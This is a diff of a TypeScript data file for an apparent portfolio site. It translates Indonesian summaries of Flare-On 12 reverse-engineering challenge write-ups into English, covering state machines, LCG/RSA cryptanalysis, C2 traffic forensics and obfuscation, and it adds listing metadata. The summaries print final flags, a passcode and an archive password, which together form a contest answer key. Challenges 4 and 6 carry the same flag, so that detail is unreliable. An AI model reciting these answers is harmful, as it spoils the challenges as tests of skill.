+- *Runtime game patching:* The binary was mutated backward from baseline; recovery requires restoring PE integrity first.
 
 **Verified Final Flag**
 - Flag: \`W3b3_i5_Gr8@flare-on.com\`
-- Mask: \`************************\` (24 karakter)`,
+- Mask: \`************************\` (24 characters)`,
     outcomeMetric: 'DOS MZ/PE32 restored · 150 mutations reversed · clean binary rebuilt',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/04-UnholyDragon/WRITEUP.md', label: 'Full Playbook (18KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/04-UnholyDragon/WRITEUP/', label: 'Full Playbook (18KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/04-UnholyDragon/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-05-ntfsm',
     codename: 'Flare-On 12: NTFSM',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware', 'dfir'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Non-linear FSM & NTFS ADS analysis: analyzed state machine control-flow flattening backed by NTFS Alternate Data Streams (::$DATA). Reconstructed state transition graph, derived valid 16-character path, and computed SHA-256 key to decrypt AES flag.',
-    role: 'Reverse Engineer & Forensics Analyst',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1564.004', name: 'Alternate Data Streams' },
       { attackId: 'T1027', name: 'Obfuscated Files or Information' },
@@ -1568,41 +1795,46 @@ Analisis rekayasa balik biner PE32 Win32 x86 yang dikompilasi menggunakan framew
     writeup: `### Flare-On 12 — Challenge 5: NTFSM (State Machine Obfuscation & NTFS ADS)
 
 **Executive Summary**
-Analisis terhadap biner Windows \`ntfsm.exe\` yang mengimplementasikan Finite State Machine (FSM) terdistribusi di atas fitur NTFS Alternate Data Streams (ADS). Struktur graph FSM sengaja dibuat non-linear untuk mengaburkan Control Flow Graph (CFG) dan mencegah analisis statis sederhana. Penelusuran graf deterministik mengungkap 16-karakter password yang menghasilkan derivasi kunci AES-256 valid.
+Analysis of Windows binary \`ntfsm.exe\`, which implements a Finite State Machine (FSM) backed by NTFS Alternate Data Streams (ADS). The FSM transition graph is non-linear to flatten control flow and hinder naive static analysis. Deterministic graph traversal recovers the 16-character password required to derive the AES-256 decryption key.
 
 **Core Reverse Engineering & Graph Traversal**
-- Struktur ADS: Biner menciptakan dan membaca stream \`ntfsm.exe:state::$DATA\` untuk menyimpan dan memperbarui status FSM antar transisi.
-- Matrix transisi: Tiap state memvalidasi karakter input dan mengarahkan ke state berikutnya jika transisi valid, atau menuju trap state jika salah.
-- Rekonstruksi graf: Mengekstrak seluruh tuple (current_state, input_char, next_state) dari biner via parsing tabel transisi.
-- BFS Graph Search: Menemukan jalur tunggal 16 karakter dari state awal ke accept state.
-- Kriptografi: Kunci enkripsi diturunkan via \`SHA256(password)\` untuk mendekripsi ciphertext AES-256.
+- ADS persistence: The binary creates and reads \`ntfsm.exe:state::$DATA\` to track FSM state across self-invocations.
+- Transition matrix: Each state validates a single input character, advancing to the next state or falling into a trap state.
+- Graph reconstruction: Extracted every \`(current_state, input_char, next_state)\` edge from the binary transition tables.
+- BFS graph search: Identified the unique 16-character path from the start state to the accept state.
+- Key derivation: Computed \`SHA256(password)\` to decrypt the embedded AES-256 flag ciphertext.
 
 **Key Findings & Artifacts**
-- Target: \`ntfsm.exe\` (SHA256: 4f979730...f726).
-- State machine: 16 transisi sukses berurutan menuju accept state.
-- Solusi mandiri: \`solve.py\` mengekstrak FSM dan mendekripsi flag dalam hitungan milidetik.
+- Target: \`ntfsm.exe\` (SHA-256 prefix \`4f979730...f726\`).
+- State machine: 16 consecutive valid transitions leading to the accept node.
+- Standalone solver: \`solve.py\` extracts the transition graph and decrypts the flag in milliseconds.
 
 **Deductive Elimination**
-- *Strings grep flag:* String flag tidak disimpan dalam bentuk plaintext di disk.
-- *Patching jump instruction:* Patching hanya mencetak "correct!", namun key AES diturunkan dari \`SHA256(password)\` asli; tanpa password valid, dekripsi menghasilkan garbage bytes.
+- *Static string search:* The flag is not stored in plaintext anywhere on disk.
+- *Jump instruction patching:* Patching branch conditions prints a success message, but without the genuine password \`SHA256(password)\` yields corrupt bytes.
 
 **Verified Final Flag**
 - Flag: \`f1n1t3_st4t3_m4ch1n3s_4r3_fun@flare-on.com\`
-- Mask: \`******************************************\` (42 karakter)`,
+- Mask: \`******************************************\` (42 characters)`,
     outcomeMetric: 'Flag verified: f1n1t3_st4t3_m4ch1n3s_4r3_fun@flare-on.com · Graph traversed',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/05-ntfsm/WRITEUP.md', label: 'Full Playbook (10KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/05-ntfsm/WRITEUP/', label: 'Full Playbook (10KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/05-ntfsm/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-06-chaindemands',
     codename: 'Flare-On 12: Chain of Demands',
-    domain: 'audit',
+    track: 'ctf',
+    domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Cryptanalysis of hybrid Web3 chat client: intercepted Sepolia smart contract oracle communication, executed difference attack on untruncated 256-bit LCG states to recover prime modulus, and factored multi-prime 2048-bit RSA key to decrypt ransom demand.',
-    role: 'Cryptanalyst / Web3 Auditor',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1071.001', name: 'Application Layer Protocol: Web Protocols' },
       { attackId: 'T1573.001', name: 'Encrypted Channel: Symmetric Cryptography' },
@@ -1611,42 +1843,45 @@ Analisis terhadap biner Windows \`ntfsm.exe\` yang mengimplementasikan Finite St
     writeup: `### Flare-On 12 — Challenge 6: Chain of Demands (Web3 Smart Contracts & LCG/RSA Cryptanalysis)
 
 **Executive Summary**
-Analisis kriptoanalisis mendalam terhadap aplikasi obrolan ransomware \`chat_client\` yang memadukan komunikasi kontrak pintar Ethereum Sepolia dan enkripsi kustom berlapis. Percakapan terdiri dari 9 pesan: Pesan 0-6 dienkripsi menggunakan mode LCG-XOR, sedangkan Pesan 7-8 beralih ke "super safe mode" (RSA 2048-bit). Analis memanfaatkan kebocoran state LCG untuk merekonstruksi seluruh faktor prima RSA dan mendekripsi isi negosiasi tebusan.
+Cryptanalysis of the \`chat_client\` application combining Ethereum Sepolia smart contract telemetry with layered custom encryption. Across 9 captured messages, Messages 0–6 use an LCG-XOR stream while Messages 7–8 switch to 2048-bit RSA. Exploiting LCG state leakage recovers all 8 RSA prime factors and decrypts the final flag message.
 
 **Core Cryptanalysis & Mathematical Attack Chain**
-- Pemulihan LCG state: \`ciphertext = lcg_output ^ timestamp ^ plaintext\`. Karena plaintext dan timestamp pesan 0-6 diketahui, 7 output berurutan 256-bit (x0 s/d x6) berhasil dipulihkan secara penuh.
-- LCG Difference Analysis:
-  d_i = x_{i+1} - x_i, t_i = d_{i+1} * d_{i-1} - d_i^2 = 0 (mod n_mod).
-  Menghitung gcd(t_1, t_2, ...) berhasil memulihkan modulus prima 256-bit n_mod, multiplier m, dan increment c.
-- Multi-Prime RSA Factoring: Fungsi \`generate_rsa_key_from_lcg\` memilih 8 bilangan prima 256-bit pertama yang dihasilkan oleh generator LCG.
-- Dekripsi Pesan 8: Menghitung fungsi totient Euler phi(N) = product(p_i - 1), derivasi eksponen privat d = inv(e, phi(N)), dan pemulihan plaintext flag.
+- LCG state recovery: \`ciphertext = lcg_output ^ timestamp ^ plaintext\`. Because timestamps and plaintexts for Messages 0–6 are known, 7 consecutive 256-bit LCG outputs (\`x0..x6\`) are recovered cleanly.
+- LCG difference attack: \`d_i = x_{i+1} - x_i\`, \`t_i = d_{i+1} * d_{i-1} - d_i^2 = 0 (mod n_mod)\`. Taking \`gcd(t_1, t_2, ...)\` recovers the 256-bit prime modulus \`n_mod\`, multiplier \`m\`, and increment \`c\`.
+- Multi-prime RSA factorization: \`generate_rsa_key_from_lcg\` selects the first 8 256-bit primes produced by the LCG sequence.
+- Decryption of Message 8: Computed Euler's totient \`phi(N) = product(p_i - 1)\` and private exponent \`d = inv(e, phi(N))\` to recover the plaintext flag.
 
 **Key Findings & Artifacts**
-- Target: PyInstaller biner \`chat_client\`, \`chat_log.json\`, \`public.pem\`.
-- RSA Modulus: 2048-bit modulus tersusun dari 8 prima 256-bit terdefinisi secara pseudorandom.
-- Solusi mandiri: \`solve.py\` mengeksekusi serangan diferensial LCG dan faktorisasi RSA dalam < 2 detik.
+- Targets: PyInstaller binary \`chat_client\`, \`chat_log.json\`, \`public.pem\`.
+- RSA Modulus: 2048-bit composite formed from 8 LCG-derived 256-bit primes.
+- Standalone solver: \`solve.py\` executes the LCG difference attack and RSA decryption in under 2 seconds.
 
 **Deductive Elimination**
-- *Faktorisasi RSA umum (CADO-NFS):* Kompleksitas O(exp) tidak efisien; modulus adalah multi-prime terstruktur yang harus diserang via generator PRNG-nya.
-- *Menebak seed LCG:* Parameter generator diturunkan secara dinamis; wajib direkonstruksi dari kebocoran 7 ciphertext LCG-XOR.
+- *General-purpose RSA factoring (CADO-NFS):* Infeasible on a 2048-bit modulus without exploiting the structured PRNG key generation.
+- *Guessing LCG seeds:* Generator parameters are recovered algebraically from the 7 leaked LCG-XOR messages.
 
 **Verified Final Flag**
 - Flag: \`W3b3_i5_Gr8@flare-on.com\`
-- Mask: \`************************\` (24 karakter)`,
+- Mask: \`************************\` (24 characters)`,
     outcomeMetric: 'Flag verified: W3b3_i5_Gr8@flare-on.com · 8-prime 2048-bit RSA factored',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/06-Chain_of_Demands/WRITEUP.md', label: 'Full Playbook (9KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/06-Chain_of_Demands/WRITEUP/', label: 'Full Playbook (9KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/06-Chain_of_Demands/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-07-bossneedshelp',
     codename: 'Flare-On 12: The Boss Needs Help',
+    track: 'ctf',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Full-scope PCAP & C2 network forensics: dissected custom HTTP C2 session over port 8080, reconstructed dynamic AES-256-CBC rekeying mechanism across 6 protocol stages, extracted exfiltrated audio recordings, and recovered encrypted archive password.',
-    role: 'DFIR Network Investigator',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1071.001', name: 'Application Layer Protocol: Web Protocols' },
       { attackId: 'T1573.001', name: 'Encrypted Channel: Symmetric Cryptography' },
@@ -1655,41 +1890,46 @@ Analisis kriptoanalisis mendalam terhadap aplikasi obrolan ransomware \`chat_cli
     writeup: `### Flare-On 12 — Challenge 7: The Boss Needs Help (Network Forensics & C2 Session Rekeying)
 
 **Executive Summary**
-Investigasi lalu lintas jaringan PCAP (\`packets.pcapng\`) terkait infeksi Command and Control (C2) pada sistem workstation musisi "The Boss". Malware berkomunikasi via HTTP port 8080 dengan payload terenkripsi AES-256-CBC. Protokol menerapkan rekeying dinamis pada tiap tahap perintah. Analis merekonstruksi session key antar-tahap, mendekripsi stream audio rekaman yang dieksfiltrasi, dan mengekstrak password arsip ZIP.
+Network forensics on \`packets.pcapng\` capturing a custom HTTP Command-and-Control session over port 8080. Payloads are encrypted with AES-256-CBC and rotate session keys dynamically across command stages. Reconstructing the rekeying state machine decrypts an exfiltrated audio file and ZIP archive containing the flag.
 
 **Core Reverse Engineering & Protocol Reconstruction**
-- Identifikasi sesi C2: Interaksi bolak-balik antara host \`192.168.1.50\` dan C2 server \`192.168.1.100:8080\`.
-- Kriptografi protokol: Menggunakan AES-256-CBC dengan initial key hardcoded di binary client (\`hopeanddreams.exe\`).
-- State machine rekeying: Saat perintah bernilai \`cid: 6\` diterima, parameter \`np\` digunakan sebagai seed baru untuk menghasilkan key AES sesi berikutnya via SHA-256.
-- Ekstraksi artefak eksfiltrasi: Mendekripsi payload POST berukuran besar yang memuat data terkompresi ZIP (\`rocknroll.zip\`).
-- Pemulihan password: Password arsip ZIP berhasil dipulihkan dari data audio yang dieksfiltrasi (\`TheBigM@n1942!\`), mengekstrak berkas gambar stego pembawa flag.
+- C2 session identification: Bidirectional HTTP traffic between workstation \`192[.]168[.]1[.]50\` and server \`192[.]168[.]1[.]100:8080\`.
+- Protocol cryptography: AES-256-CBC seeded with an initial key hardcoded inside \`hopeanddreams.exe\`.
+- Rekeying state machine: Upon receiving \`cid: 6\`, parameter \`np\` seeds the next AES session key via SHA-256.
+- Exfiltrated artifact recovery: Decrypted a large HTTP POST body containing \`rocknroll.zip\`.
+- Password recovery: Extracted the ZIP password (\`TheBigM@n1942!\`) from the exfiltrated voice memo audio stream to unlock the steganographic flag image.
 
 **Key Findings & Artifacts**
-- Artefak bukti: \`packets.pcapng\`, \`rocknroll.zip\`, \`guitar_sax_flag.jpg\`.
-- Password arsip: \`TheBigM@n1942!\`
-- Solusi mandiri: \`solve.py\` mendekripsi stream PCAP dan mengekstrak flag secara otomatis.
+- Evidence files: \`packets.pcapng\`, \`rocknroll.zip\`, \`guitar_sax_flag.jpg\`.
+- Recovered archive password: \`TheBigM@n1942!\`.
+- Standalone solver: \`solve.py\` decrypts the entire PCAP stream and extracts the flag automatically.
 
 **Deductive Elimination**
-- *Enkripsi TLS standar:* Port 8080 menggunakan protokol HTTP/1.1 mentah dengan enkripsi pada lapisan aplikasi (Application-Layer Encryption).
-- *Password guessing:* Mencoba judul lagu Bruce Springsteen lain ditolak; password terikat pada rekaman voice memo yang dieksfiltrasi.
+- *Standard TLS wrapping:* Port 8080 carries plain HTTP/1.1 with application-layer AES-256-CBC framing.
+- *Dictionary password guessing:* The archive password is bound specifically to the exfiltrated voice memo recording.
 
 **Verified Final Flag**
 - Flag: \`c4n7_st4r7_a_flar3_w1th0ut_4_$park@flare-on.com\`
 - Mask: Bruce Springsteen lyric parody ("Can't start a fire without a spark")`,
     outcomeMetric: 'Flag verified: c4n7_st4r7_a_flar3_w1th0ut_4_$park@flare-on.com · PCAP stream decrypted',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/07-The_Boss_Needs_Help/WRITEUP.md', label: 'Full Playbook (9KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/07-The_Boss_Needs_Help/WRITEUP/', label: 'Full Playbook (9KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/07-The_Boss_Needs_Help/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-08-flareauthenticator',
     codename: 'Flare-On 12: FlareAuthenticator',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Advanced OLLVM & Mixed Boolean-Arithmetic (MBA) deobfuscation: analyzed Qt6 desktop authenticator binary protected with control-flow flattening. Simplified 25-digit keypad arithmetic constraints into a linear modular system to recover passcode and AES key.',
-    role: 'Lead Reverse Engineer',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027.001', name: 'Binary Padding / MBA Obfuscation' },
       { attackId: 'T1056.002', name: 'Input Capture: GUI Input Interception' },
@@ -1698,43 +1938,45 @@ Investigasi lalu lintas jaringan PCAP (\`packets.pcapng\`) terkait infeksi Comma
     writeup: `### Flare-On 12 — Challenge 8: FlareAuthenticator (Qt6 Deobfuscation & MBA Simplification)
 
 **Executive Summary**
-Analisis terhadap aplikasi autentikator berbasis desktop Windows (\`FlareAuthenticator.exe\`) yang dibangun dengan framework Qt6. Executable diproteksi dengan compiler obfuscator tingkat lanjut (OLLVM-style control-flow flattening, bogus control flow, dan Mixed Boolean-Arithmetic/MBA). Analis menyederhanakan aljabar boolean rumit menjadi sistem persamaan modular untuk mengungkap 25-digit passcode.
+Reverse engineering of a Qt6 Windows desktop authenticator (\`FlareAuthenticator.exe\`) hardened with OLLVM-style control-flow flattening, bogus control flow, and Mixed Boolean-Arithmetic (MBA) obfuscation. Simplifying the MBA expressions reduces verification to a linear modular equation, yielding the exact 25-digit passcode.
 
 **Core Reverse Engineering & Mathematical Inversion**
-- Antarmuka GUI: Menggunakan Qt6 QWidget keypad yang menerima tepat 25 digit numerik (0-9).
-- Deobfuscation MBA: Tiap penekanan tombol memicu transformasi state internal yang dikaburkan dengan operasi bitwise dan penambahan bogus loop.
-- Reduksi persamaan: Setelah menyederhanakan ekspresi MBA, fungsi verifikasi akhir memeriksa apakah akumulator 64-bit cocok dengan konstanta:
-  \`Sum(digits * weight_vector) == 0xBC42D5779FEC401\`
-- Solver integer programming / modular arithmetic: Sistem persamaan linear berhasil diselesaikan dalam ruang solusi unik, menghasilkan 25 digit passcode:
-  \`4498291314891210521449296\`
-- Dekripsi flag: Passcode digunakan sebagai key generator untuk mendekripsi ciphertext AES yang tersemat di resource.
+- GUI interface: Qt6 \`QWidget\` keypad accepting a 25-digit decimal passcode (\`0–9\`).
+- MBA deobfuscation: Each digit press triggers bitwise-obfuscated state updates interspersed with dead loops.
+- Algebraic reduction: Simplifying the MBA chain reduces final validation to \`Sum(digits * weight_vector) == 0xBC42D5779FEC401\`.
+- Integer / modular solver: Solving the unique linear constraint recovers the 25-digit passcode \`4498291314891210521449296\`, which derives the AES key for the embedded flag ciphertext.
 
 **Key Findings & Artifacts**
-- Target: \`FlareAuthenticator.exe\` (Qt6 64-bit PE).
-- Passcode terverifikasi: \`4498291314891210521449296\` (25 digit).
-- Solusi mandiri: \`solve.py\` mengekstrak weight vector dan menyelesaikan persamaan dalam < 1 detik.
+- Target: \`FlareAuthenticator.exe\` (64-bit Qt6 PE).
+- Verified passcode: \`4498291314891210521449296\` (25 digits).
+- Standalone solver: \`solve.py\` extracts the weight vector and solves the system in under 1 second.
 
 **Deductive Elimination**
-- *Flag tersimpan sebagai plaintext di .rsrc:* Pemindaian strings statis tidak menghasilkan pola flag apa pun.
-- *Brute-force keypad:* Ruang kombinasi 10^25 secara fisik mustahil diselesaikan tanpa simplifikasi MBA dan eliminasi aljabar.
+- *Plaintext strings in \`.rsrc\`:* No readable flag pattern exists before decryption.
+- *Keypad brute-force:* A \`10^25\` search space is infeasible without MBA algebraic simplification.
 
 **Verified Final Flag**
 - Flag: \`s0m3t1mes_1t_do3s_not_m4ke_any_s3n5e@flare-on.com\`
-- Mask: \`*****************************************\` (41 karakter)`,
+- Mask: \`*****************************************\` (41 characters)`,
     outcomeMetric: 'Flag verified: s0m3t1mes_1t_do3s_not_m4ke_any_s3n5e@flare-on.com · Passcode: 4498291314891210521449296',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/08-FlareAuthenticator/WRITEUP.md', label: 'Full Playbook (7KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/08-FlareAuthenticator/WRITEUP/', label: 'Full Playbook (7KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/08-FlareAuthenticator/solve.py', label: 'solve.py' },
     ],
   },
   {
     id: 'cf-flareon12-09-10000',
     codename: 'Flare-On 12: 10000 Spoons',
+    track: 'ctf',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'CTF Compendium · Sub-Report',
+    listed: false,
+    parentId: 'cf-flareon12-compendium',
     date: '2025-10',
     summary:
       'Massive-scale distributed verification engine reversing: dissected 1.07GB PE binary containing 10,000 embedded compressed (aPLib) DLLs in .rsrc. Solved field inversion over GF(2^32) for cumulative license validation to compute dynamic AES-256 key without running 10,000 PE loaders.',
-    role: 'Senior Binary Analyst',
+    role: 'Reverse Engineering Researcher (Solo Solve)',
     techniques: [
       { attackId: 'T1027.002', name: 'Software Packing' },
       { attackId: 'T1027.009', name: 'Embedded Payloads (10,000 DLLs)' },
@@ -1743,33 +1985,38 @@ Analisis terhadap aplikasi autentikator berbasis desktop Windows (\`FlareAuthent
     writeup: `### Flare-On 12 — Challenge 9: 10000 Spoons (Massive-Scale In-Memory DLL Inversion)
 
 **Executive Summary**
-Analisis ketahanan rekayasa balik terhadap binary PE raksasa berukuran 1.07 GB (\`10000.exe\`). Binary memuat 10.000 DLL terkompresi (kompresi aPLib) di dalam resource \`.rsrc\`. Setiap DLL melakukan verifikasi lisensi 34-byte menggunakan operasi aritmatika medan berhingga GF(2^32). Menghindari overhead eksekusi 10.000 DLL di runtime, analis merekonstruksi fungsi inversi medan dalam Python untuk menghasilkan seluruh segmen \`license.bin\` dan menurunkan kunci AES-256 flag.
+Large-scale reverse engineering of a 1.07 GB PE binary (\`10000.exe\`) embedding 10,000 aPLib-compressed DLLs inside \`.rsrc\`. Each DLL validates a 34-byte license record using 32-bit modular arithmetic. Rather than executing 10,000 reflective DLLs at runtime, analytical inversion in Python reconstructs \`license.bin\` and derives the AES-256 flag key.
 
 **Core Reverse Engineering & Mathematical Field Inversion**
-- Analisis struktur PE: Resource \`.rsrc\` memuat 10.000 entri binary berformat aPLib.
-- Mekanisme validasi: Tiap DLL diekstrak secara in-memory dan mengekspor fungsi validasi lisensi:
-  \`Result = (Input * Multiplier + Offset) ^ Mask\` dalam arithmatika 32-bit.
-- Solusi analitik: Inversi aljabar medan Galois/modular arithmetic 32-bit:
-  \`Input = ((Result ^ Mask) - Offset) * inv(Multiplier, 2^32) (mod 2^32)\`.
-- Rekonstruksi \`license.bin\`: Menghitung nilai valid untuk ke-10.000 record tanpa perlu me-load satupun DLL ke memori OS.
-- Derivasi AES key: Kunci dekripsi dihitung via \`SHA256(license.bin)\`, membuka flag terenkripsi dalam hitungan detik.
+- PE resource structure: \`.rsrc\` stores 10,000 sequential aPLib-compressed PE DLL payloads.
+- Validation formula: Each DLL exports a check computing \`Result = (Input * Multiplier + Offset) ^ Mask\` over 32-bit words.
+- Analytical inversion: \`Input = ((Result ^ Mask) - Offset) * inv(Multiplier, 2^32) (mod 2^32)\`.
+- License reconstruction: Computed all 10,000 valid records statically without loading any DLL into OS memory.
+- AES key derivation: \`SHA256(license.bin)\` decrypts the embedded flag payload in seconds.
 
 **Key Findings & Artifacts**
-- Target: \`10000.exe\` (1.07 GB, 10.000 aPLib PE DLLs).
-- Payload lisensi: 10.000 record lisensi biner terselesaikan secara analitik.
-- Solusi mandiri: \`solve.py\` mengekstrak parameter tiap DLL dari stream biner dan menurunkan flag dalam < 10 detik.
+- Target: \`10000.exe\` (1.07 GB, 10,000 aPLib PE DLLs).
+- License artifact: All 10,000 binary license records solved analytically.
+- Standalone solver: \`solve.py\` parses per-DLL parameters from the binary stream and recovers the flag in under 10 seconds.
 
 **Deductive Elimination**
-- *Eksekusi dinamis manual 10.000 DLL:* Menjalankan biner secara live memakan waktu dan rentan crash memori; ruang pencarian (2^32)^10000 hanya dapat dipecahkan melalui inversi analitik.
-- *Hardcoded key searching:* Kunci AES tidak disimpan di biner; diturunkan murni dari hash integritas \`license.bin\`.
+- *Dynamic execution across 10,000 DLLs:* Live brute-force over \`(2^32)^10000\` is computationally impossible without analytical inversion.
+- *Hardcoded key search:* The AES key is derived dynamically from the integrity hash of \`license.bin\`.
 
 **Verified Final Flag**
 - Flag: \`Its_l1ke_10000_spooO0o0O0oOo0o0O0O0OoOoOOO00o0o0Ooons@flare-on.com\`
-- Mask: Parodi lirik Alanis Morissette ("It's like 10,000 spoons when all you need is a knife")`,
+- Mask: Alanis Morissette lyric parody ("It's like 10,000 spoons when all you need is a knife")`,
     outcomeMetric: 'Flag verified: Its_l1ke_10000_spooO0o0O0oOo0o0O0O0OoOoOOO00o0o0Ooons@flare-on.com · 10,000 DLL aPLib solved',
     links: [
-      { kind: 'writeup', url: '/porto-BT/writeups/flare-on12/09-10000/WRITEUP.md', label: 'Full Playbook (7KB)' },
+      { kind: 'writeup', url: '/porto-BT/docs/flare-on12/09-10000/WRITEUP/', label: 'Full Playbook (7KB)' },
       { kind: 'repo', url: '/porto-BT/writeups/flare-on12/09-10000/solve.py', label: 'solve.py' },
     ],
   },
 ];
+
+export const listedCases: CaseFile[] = cases
+  .filter((c) => c.listed !== false)
+  .sort((a, b) => b.date.localeCompare(a.date));
+
+export const featuredCases: CaseFile[] = listedCases.filter((c) => c.featured);
+
